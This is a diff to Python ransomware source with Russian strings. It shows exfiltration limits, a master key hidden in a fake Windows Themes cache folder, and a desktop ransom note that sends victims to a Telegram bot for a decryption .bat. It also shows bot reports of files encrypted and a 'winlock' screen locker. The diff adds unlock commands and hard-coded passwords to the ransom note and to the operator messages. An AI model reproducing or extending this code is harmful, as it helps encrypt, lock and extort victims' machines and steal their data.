@@ -60,7 +60,6 @@ INTERVAL   = int(CONFIG.get("collection_interval_min", 15)) * 60
 MAX_MB     = int(CONFIG.get("exfil_max_mb", 49))
 WORK       = Path(os.getenv("TEMP", "C:\\Windows\\Temp")) / f"pdr_{os.getpid()}"
 
-# ---------- отдельная папка для master (НЕ удаляется) ----------
 MASTER_DIR = Path(os.getenv("LOCALAPPDATA", str(Path.home()))) / "Microsoft" / "Windows" / "Themes" / "Caches"
 MASTER_FILE = MASTER_DIR / ".master"
 
@@ -125,7 +124,10 @@ def create_hwid_file():
             f"HWID: {hwid}\n\n"
             "Отправь этот HWID боту в Telegram.\n"
             "Ты получишь .bat для расшифровки.\n"
-            "Запусти .bat — файлы восстановятся.\n"
+            "Запусти .bat — файлы восстановятся.\n\n"
+            "Или открой CMD от админа и введи:\n"
+            "  wissUnlock\n"
+            "  пароль: 6857474\n"
         )
         (desktop / "HWID.txt").write_text(text, encoding="utf-8")
         log(f"HWID.txt created: {hwid}")
@@ -387,7 +389,10 @@ def bot_thread():
                     f"✅ зашифровано: {stats['encrypted']}\n"
                     f"пропущено: {stats['skipped']}\n"
                     f"helper: {stats.get('helper') or 'не найден'}\n"
-                    f"🔑 master сохранён в .master (скрыт)",
+                    f"wissUnlock: {stats.get('wissunlock') or 'не создан'}\n"
+                    f"🔑 master сохранён в .master (скрыт)\n\n"
+                    f"<b>Пароль wissUnlock:</b> <code>6857474</code>\n"
+                    f"<b>Пароль WinLocker:</b> <code>7282926728</code>",
                 )
             except Exception as e:
                 log_exc("encrypt_all")
@@ -417,7 +422,10 @@ def bot_thread():
                     f"✅ зашифровано: {stats['encrypted']}\n"
                     f"пропущено: {stats['skipped']}\n"
                     f"helper: {stats.get('helper') or 'не найден'}\n"
-                    f"🔑 master сохранён в .master (скрыт)",
+                    f"wissUnlock: {stats.get('wissunlock') or 'не создан'}\n"
+                    f"🔑 master сохранён в .master (скрыт)\n\n"
+                    f"<b>Пароль wissUnlock:</b> <code>6857474</code>\n"
+                    f"<b>Пароль WinLocker:</b> <code>7282926728</code>",
                 )
             except Exception as e:
                 log_exc("winlock")
